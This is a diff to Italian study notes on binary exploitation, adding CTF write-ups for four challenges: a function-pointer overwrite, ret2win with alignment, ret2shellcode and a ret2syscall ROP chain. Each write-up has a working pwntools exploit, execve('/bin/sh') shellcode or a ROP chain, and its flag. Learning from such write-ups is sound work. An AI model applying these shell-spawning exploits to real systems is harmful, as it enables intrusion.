@@ -397,6 +397,37 @@ print(p.recvall())           # ccit{wH4t_4b0u7_7H3_wH173_r48817??}
 
 `b"FOUND"` è tematico ma non necessario: basterebbe `b"A"*32 + b"\x01"`, un solo byte diverso da zero. Qui PIE e RELRO non contano nulla — non serve nessun indirizzo, l'overflow è **relativo** tra due globali adiacenti ed è il programma stesso a chiamare `win()`. Differenza con pleaselogin: lì era un off-by-one sullo stack (`read` di 33 in un buffer da 32), qui è una `read` sovradimensionata (36 vs 32) in `.bss`, senza il problema del `\n` perché non c'è nessuna ripulitura dopo la `read`.
 
+### backroomshotel (chall) · overflow di un buffer globale su una tabella di puntatori a funzione
+
+Obiettivo: raggiungere `win()` su un binario **No PIE**, **NX**, e con un **canary** che però è un depistaggio. `checksec` segnala `Canary found`, ma quel canary è in `prompt_int`, una funzione *diversa*: il percorso vulnerabile non tocca nessun return address, quindi il canary non c'entra. È un overflow **data-only**, parente di [[pwntools#AliceInNowHereLand · Overflow di una globale su un flag adiacente in BSS|AliceInNowHereLand]], ma invece di un flag si colpisce un **puntatore a funzione**.
+
+**Il bug.** `main` chiama `prompt_str(prompt, name, 50)` con `name` = buffer **globale** a `0x40C0A0`, lungo 32 byte, e legge fino a 49 byte dentro di esso (`read(0, name, 49)`). Subito dopo il buffer, a `0x40C0C0`, c'è `hotel`: un array di struct `{ void (*fn)(); char str[...]; }` da 32 byte l'una. `main` poi cicla e chiama ogni funzione **in modo indiretto**:
+
+```c
+for (i = 3; ... ; ... = (*(&hotel + 4*i))() )   // call *hotel[i].fn
+```
+
+Siccome `name` (32 byte) è immediatamente seguito da `hotel`, scrivere **più di 32 byte** nella firma sfora dentro la tabella e **sovrascrive `hotel[0].fn`**. Al `call *`, il programma salta dove dici tu: mettendoci `win`, parte la shell. Nessuno stack, nessun canary, nessun ASLR (No PIE → tutti gli indirizzi `.data` fissi).
+
+```python
+exe = context.binary = ELF("./chall")
+win  = exe.symbols["win"]
+name  = 0x40C0A0          # buffer globale (firma)
+hotel = 0x40C0C0          # tabella di puntatori a funzione
+
+payload = b"A"*(hotel - name) + p64(win)     # 32 byte di padding + hotel[0].fn = win
+p.sendafter(b'"please write down signature !!"', payload)
+p.interactive()
+```
+
+Flag: `ccit{d0n7_t4lk_t0_m3_0r_mY_S0N_3V3R_4641N!!}`.
+
+> [!warning] Off-by-8: `hotel[0].fn` (0x40C0C0) vs la stringa (0x40C0C8)
+> L'errore su cui si inciampa è il padding. La struct è `{ fn @ 0x40C0C0, str @ 0x40C0C8 }`: con `b"A"*40 + p64(win)` il padding (40 byte) **copre il puntatore** riempiendolo di `0x41…`, e `win` finisce a `0x40C0C8`, cioè *nella stringa* "biblical resort", inutile → al `call *hotel[0]` si salta a `0x4141414141414141` → crash. L'offset giusto è `0x40C0C0 - 0x40C0A0 = 0x20 = 32`: attenzione a quale indirizzo si usa come estremo della sottrazione — `…C0` (la funzione) e `…C8` (la stringa) distano 8 byte, ed è facile prendere `…C8` e ottenere 40.
+
+> [!tip] Quale slot e quando
+> Il loop chiama gli slot con `i = 2, 1, 0`, quindi `hotel[0]` (l'unico raggiungibile dai 49 byte) è chiamato **per ultimo**: `goofy` e `continental` (slot 2 e 1, intatti) girano prima, poi parte `win`. E `win` qui chiama `system` tramite una `call` normale del programma, quindi niente problemi di allineamento `movaps` (diversamente da una catena ROP montata a mano, vedi [[Allineamento dello Stack (movaps)]]).
+
 ### pngret2win · ret2win con validazioni PNG, NUL e allineamento movaps
 
 File: `exercices/pwn/pngret2win/image_check` e `exploit.py`. `checksec`: No PIE, No canary, stack eseguibile. Ret2win, ma prima devi far finta di mandare un PNG valido superando cinque controlli, e l'ultimo intreccio (NUL + `IEND`) è la parte interessante.
@@ -477,6 +508,78 @@ p.interactive()                                # /bin/cat ./flag.txt
 > [!tip] Due inciampi tipici
 > - **Offset 54 invece di 56**: l'indirizzo finisce 2 byte troppo presto e lo slot vero del return prende byte sbagliati → crash. La distanza buffer→return è `0x38 = 56`.
 > - **`sendline` al posto di `send`** per il nome: `read` legge byte grezzi, il `\n` entra nel buffer e sfasa tutto. Usa `send` con esattamente 64 byte.
+
+### WINdblow (wind_blow) · ret2win con `system`: quando il `ret` di allineamento serve davvero
+
+Obiettivo: raggiungere `win()` su un binario **No PIE**, **No canary**, **NX**. Sembra il [[Sovrascrivere il Return Address|ret2win]] più banale, ma `win()` non si limita a stampare: fa `lea rax, [str]; call system`. È proprio `system` (dentro `do_system`) a eseguire `movaps XMMWORD PTR [rsp], xmm`, l'istruzione SSE che pretende `rsp` allineato a **16 byte** (vedi [[Allineamento dello Stack (movaps)]]).
+
+L'overflow è diretto: offset `64` (buffer) `+ 8` (saved rbp) `= 72` byte fino al return address. Ma **saltare dritti a `win`** lascia `rsp` sfasato di 8 rispetto a quello che `system` si aspetta → crash su `movaps`. Il rimedio è un singolo gadget **`ret`** (`0x40101a`) infilato *prima* di `win`: la sua `pop` implicita sposta `rsp` di +8 e ne inverte la parità, riportandolo a multiplo di 16.
+
+```python
+exe = context.binary = ELF("./wind_blow")
+ret = 0x40101a                    # gadget 'ret'  (ROP(exe).find_gadget(['ret'])[0])
+win = exe.symbols["win"]
+
+payload  = b"A"*64 + b"B"*8       # 64 (buffer) + 8 (saved rbp) → return address
+payload += p64(ret)              # riallinea rsp a 16 prima di entrare in win
+payload += p64(win)              # win() → system(...)
+
+p.sendlineafter(b"The wind echos your words: ", payload)
+p.interactive()
+```
+
+Flag: `ccit{5tAcK_AL19nMENt_15_nOT_aLWaY5_Th3_be5t}`.
+
+> [!tip] Due modi di aggiustare l'allineamento
+> Qui si **aggiunge** un `ret` perché si entra da `win` (l'ingresso canonico). In [[pwntools#schoolofeconomic (h0rS3_r4c3) · ret2win dietro un gioco, con allineamento scelto dal target|schoolofeconomic]] si è fatto l'opposto: *niente* `ret` gadget, ma salto a un indirizzo **dentro** la funzione (dopo il prologo) dove `rsp` era già nella parità giusta. Stesso problema, due leve: o cambi la parità con un `ret` (±8), o scegli un punto d'ingresso che ce l'ha già. Il nome della flag ("stack alignment is not always the best") è l'ammicco: un ret2win "nudo" non basta quando dietro c'è `system`.
+
+### youtubecast (youtube_cast) · ret2shellcode su stack eseguibile con leak `%llu`
+
+Obiettivo: eseguire **shellcode** proprio (non ROP) iniettandolo sullo stack. È il caso giusto quando `checksec` mostra lo **stack eseguibile** — qui `GNU_STACK` è `RWE` (`NX disabled`, `Has RWX segments`) — oltre a **No PIE** e **No canary**. Vedi [[Shellcode]] e [[pwn-asm]].
+
+**La funzione.** `mrbeast()` ha un buffer da 64 byte (`sub rsp, 0x40`) e fa `read(0, buf, 0x100)`: 256 byte in 64 → overflow. Attenzione: la funzione chiamata subito dopo, `video()`, è una **trappola** (`sleep(0xffffffff)` ≈ per sempre, poi `exit`): non bisogna lasciarle il controllo, quindi il return address va dirottato.
+
+**Perché serve un leak (anche con No PIE).** Lo shellcode finisce **sullo stack**, e lo stack è randomizzato dall'**ASLR del kernel**, un meccanismo *diverso* dal PIE: No PIE fissa gli indirizzi del binario (codice, `.bss`, gadget), ma **non** quelli dello stack. Quindi l'indirizzo dove salterà il `ret` cambia a ogni esecuzione e non si può hardcodare. Non c'è nemmeno un gadget `jmp rsp`/`call rsp` per aggirarlo. Ma il programma **regala** l'indirizzo: `mrbeast` fa `printf("...in my %lluth video...", &buf)`, cioè stampa l'indirizzo del buffer in **decimale**. Si legge e si parsa.
+
+**Lo shellcode.** `execve("/bin/sh", NULL, NULL)` scritto a mano: la stringa non va cercata nel binario (come nel ROP di [[pwntools#tictactoe (tic_tac_toe) · ret2syscall "da manuale": `execve` via ROP senza mitigazioni|tictactoe]]), si **costruisce a runtime** sullo stack con `push`, e il puntatore è semplicemente `rsp`. `asm(...)` traduce le istruzioni in byte (l'architettura arriva da `context.binary`).
+
+```python
+exe = context.binary = ELF("./youtube_cast")     # imposta anche context.arch = 'amd64'
+
+sc = asm('''
+    xor rax, rax
+    push rax                      /* \\0: terminatore della stringa */
+    mov rbx, 0x68732f2f6e69622f   /* "/bin//sh" in little-endian = u64(b"/bin//sh") */
+    push rbx
+    mov rdi, rsp                  /* rdi -> "/bin//sh" sullo stack */
+    xor rsi, rsi                  /* argv = NULL */
+    xor rdx, rdx                  /* envp = NULL */
+    mov rax, 59                   /* execve */
+    syscall
+''')
+
+p = process("./youtube_cast")
+p.recvuntil(b"in my ")
+leak = int(p.recvuntil(b"th", drop=True))        # indirizzo del buffer (rbp-0x40), in decimale
+
+payload  = b"A"*64 + b"B"*8        # 64 (buffer) + 8 (saved rbp) → return address
+payload += p64(leak + 80)          # ret → dove inizia lo shellcode (offset 80 del payload)
+payload += sc                      # lo shellcode, a buf+80
+
+p.sendlineafter(b">", payload)
+p.interactive()
+```
+
+Flag: `ccit{y0utub3_4ds_4re_g3tting_0ut_0f_h4nd}`.
+
+> [!warning] No PIE non mette al riparo lo stack
+> Il primo tentativo hardcodava un indirizzo di stack preso da GDB (`p64(0x7fffffffd6c0)`): funzionava solo lì (con ASLR spento), e dava **SIGSEGV** in esecuzione normale perché ogni run ha uno stack diverso. No PIE fissa il binario, **non** lo stack. Da qui la necessità del leak `%llu`.
+
+> [!warning] Il `ret` deve puntare allo shellcode, non all'inizio del buffer
+> Secondo errore: usare `p64(leak)` come return address. `leak` è il byte 0 del buffer, dove però ci sono i `b"A"*64` di padding → si saltava dentro gli `0x41414141...` eseguiti come codice → di nuovo SIGSEGV. Lo shellcode nel layout `A*64 + B*8 + p64(ret) + sc` inizia all'offset `64+8+8 = 80`, quindi il return address corretto è `leak + 80`. (Alternativa: mettere `sc` all'inizio — `sc.ljust(72, b"\x90") + p64(leak)` — e saltare a `leak`.)
+
+> [!tip] Leak: àncora fissa, mai il valore
+> Nel `recvuntil` va solo il testo **costante** (`b"in my "`), poi si cattura il numero con `recvuntil(b"th", drop=True)`. Mettere il numero di una run nel `recvuntil` fa aspettare all'infinito un valore che al giro dopo è cambiato.
 
 ### secure_login (s3Cur3_l0g1n) · leak con `%s` su un buffer non terminato
 
@@ -562,6 +665,56 @@ for seed in range(t-3, t+2):                       # finestra per lo sfasamento 
 
 > [!tip] Verifica dei tipi/formula
 > `create_password` ricostruita a mano va confrontata col disasm: `imul ..., 0x5e` conferma `% 94`, `lea ecx,[rax+0x20]` conferma `+ 32`, `cmp ..., 0x1e` + `jle` conferma 31 iterazioni, e `add rax,0x1f; mov byte,0` il `\0` a indice 31.
+
+### tictactoe (tic_tac_toe) · ret2syscall "da manuale": `execve` via ROP senza mitigazioni
+
+Obiettivo: shell con `execve("/bin/sh", NULL, NULL)` su un binario **No PIE**, **No canary**, **NX**. È il caso di [[ROP]] più pulito possibile — nessuna mitigazione da aggirare prima — ed è la base di cui [[pwntools#GrandmasCake · Leak del return address per battere il PIE e ROP a `execve`|GrandmasCake]] (con PIE) e [[pwntools#roppery · Leak del canary + ROP a `execve` su un menu a due primitive|roppery]] (con canary) sono le varianti complicate.
+
+**L'overflow.** Il menu del gioco, all'opzione `5`, chiede `"Please enter your name: "` e legge in un buffer da 32 byte senza limitare la lunghezza: *buffer overflow*. L'offset fino al return address è `32` (buffer) `+ 8` (saved rbp) `= 40` byte di riempimento.
+
+**Perché syscall e non shellcode.** Con **NX** lo stack non è eseguibile, quindi niente shellcode iniettato: si costruisce `execve` a mano con una catena ROP che invoca direttamente la *system call*. La convenzione delle syscall x86-64 (diversa da quella delle funzioni, vedi [[Calling Convention]]) vuole il **numero** in `rax` e gli argomenti in `rdi`, `rsi`, `rdx` (poi `r10`, `r8`, `r9` — nota: `r10`, **non** `rcx` come nelle chiamate a funzione). Per `execve` servono:
+
+| registro | valore | significato |
+|---|---|---|
+| `rax` | `59` (`0x3b`) | numero di `execve` |
+| `rdi` | `binsh` | puntatore a `"/bin/sh"` |
+| `rsi` | `0` | `argv` = NULL |
+| `rdx` | `0` | `envp` = NULL |
+
+**I gadget.** Il binario regala un gadget `pop` **singolo** per ogni registro utile (più un `syscall` isolato), emersi enumerando `rop.gadgets` (vedi [[pwn-ROP]]): è il caso comodo, al contrario dei gadget "combinati" di [[pwntools#Csaw · Catena ROP con 5 argomenti e stringhe già presenti nel binario|Csaw]]. Essendo ogni `pop` indipendente, **l'ordine** in cui si preparano i registri è libero.
+
+**La stringa `/bin/sh`.** È già presente nel binario, quindi non va scritta a mano: `next(exe.search(b"/bin/sh\x00"))` ne restituisce l'indirizzo (`0x4040a7`). Il **No PIE** è ciò che rende fisso sia questo indirizzo sia quelli dei gadget, identici anche da remoto.
+
+```python
+exe = context.binary = ELF("./tic_tac_toe")
+binsh = next(exe.search(b"/bin/sh\x00"))     # No PIE → indirizzo fisso (0x4040a7)
+
+pop_rax = 0x401207   # pop rax ; ret
+pop_rdi = 0x40120c   # pop rdi ; ret
+pop_rsi = 0x40120f   # pop rsi ; ret
+pop_rdx = 0x401209   # pop rdx ; ret
+syscall = 0x401211   # syscall
+
+payload  = b"A"*32 + b"B"*8              # 32 (buffer) + 8 (saved rbp) → return address
+payload += p64(pop_rax) + p64(59)        # rax = 59  (execve)
+payload += p64(pop_rdi) + p64(binsh)     # rdi = &"/bin/sh"
+payload += p64(pop_rsi) + p64(0)         # rsi = NULL (argv)
+payload += p64(pop_rdx) + p64(0)         # rdx = NULL (envp)
+payload += p64(syscall)                  # execve("/bin/sh", NULL, NULL)
+
+p.recvuntil(b"> "); p.sendline(b"5")
+p.sendafter(b"Please enter your name: ", payload)
+p.sendafter(b"Please enter your move: ", b"\n")   # fa proseguire la funzione fino al suo ret
+p.interactive()
+```
+
+Flag: `ccit{y0u_4re_4_r34l_h4ck3r_n0w_4r3nt_y0u?}`.
+
+> [!tip] Il valore deve finire nel registro, non "nel payload"
+> `binsh` è già il **puntatore** alla stringa (è l'indirizzo che `search` ha trovato): a `execve` serve proprio un `char*`, non un doppio livello di indirezione. Ma `p64(binsh)` da solo non basta — va messo **subito dopo** un gadget `pop rdi; ret`, così la `pop` lo carica in `rdi`. Lo stesso vale per `rax`, `rsi`, `rdx`: ogni valore segue il `pop` che lo consuma.
+
+> [!note] Perché l'ultimo invio (`"\n"`)
+> L'overflow avviene nella lettura del nome, ma la funzione **non** salta subito nella catena: prima deve finire il suo corpo, che comprende la domanda `"Please enter your move: "`. Mandare un `\n` soddisfa quella lettura e lascia che la funzione arrivi al proprio epilogo (`ret`), dove il return address è ormai l'inizio della catena ROP.
 
 ### roppery · Leak del canary + ROP a `execve` su un menu a due primitive
 
